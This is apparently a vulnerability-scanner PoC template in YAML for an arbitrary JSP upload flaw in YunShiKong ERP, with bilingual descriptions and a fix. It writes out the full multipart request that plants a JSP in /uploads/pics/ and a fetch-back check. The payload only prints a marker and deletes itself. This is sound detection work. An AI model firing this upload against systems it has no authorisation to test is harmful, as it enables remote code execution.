@@ -1,0 +1,93 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-yunshikong-testjsp-upload-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: POST
+      Url: /uploads/pics/ts7f3a9c2e8b1d4p6.jsp
+      Headers: 'Content-Type: multipart/form-data; boundary=TssPocYsk1'
+      PostData: "--TssPocYsk1\r\nContent-Disposition: form-data; name=\"file1\"; filename=\"ts7f3a9c2e8b1d4p6.jsp\"\r\nContent-Type: application/octet-stream\r\n\r\n<% out.print(\"ts7f3a9c2e8b1d4p6\");new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>\r\n--TssPocYsk1--\r\n"
+      AdditionalParams: ""
+      Remark: 向 /uploads/pics/ 目标路径直接 POST multipart 写入只回显标记并自删除的 JSP
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /uploads/pics/ts7f3a9c2e8b1d4p6.jsp
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取上传文件，验证标记回显（文件已被自删除逻辑清理）
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: 云时空ERP
+Lang:
+    - java
+Tags:
+    - upload
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 云时空商业 ERP 上传接口任意文件上传（取回验证）
+        Description: |
+            云时空商业 ERP 的上传入口对 multipart 请求未做扩展名与内容校验，直接向
+            /uploads/pics/ 目录落盘文件，JSP 文件可被解析执行造成 RCE。
+            判定依据（两步取回验证）：第 1 步上传只打印探测标记 ts7f3a9c2e8b1d4p6 的 JSP 并自删除，
+            第 2 步 GET 同路径；只有文件真的被解析执行、响应包含标记才判定漏洞，误报率极低。
+            已知边界：覆盖 /uploads/pics/ 落盘且容器解析 JSP 的部署形态；JSP 执行一次即自删除。
+        Solution: |
+            上传接口做扩展名白名单；上传目录禁用脚本解析。
+        AffectedProducts: ""
+    en:
+        Name: YunShiKong ERP Upload Endpoint Arbitrary File Upload (Fetch-back Verify)
+        Description: |
+            The upload entry of YunShiKong ERP accepts multipart writes into /uploads/pics/ without
+            extension or content checks; dropped JSP files are parsed, leading to RCE.
+            Detection (two-step fetch-back): step 1 uploads a JSP that only prints the marker
+            ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs the same path; a hit requires the file to
+            actually execute and echo the marker.
+            Known limits: covers /uploads/pics/ deployments where JSP is parsed; the JSP self-deletes
+            after one run.
+        Solution: |
+            Enforce an extension whitelist on uploads; disable script parsing in upload directories.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
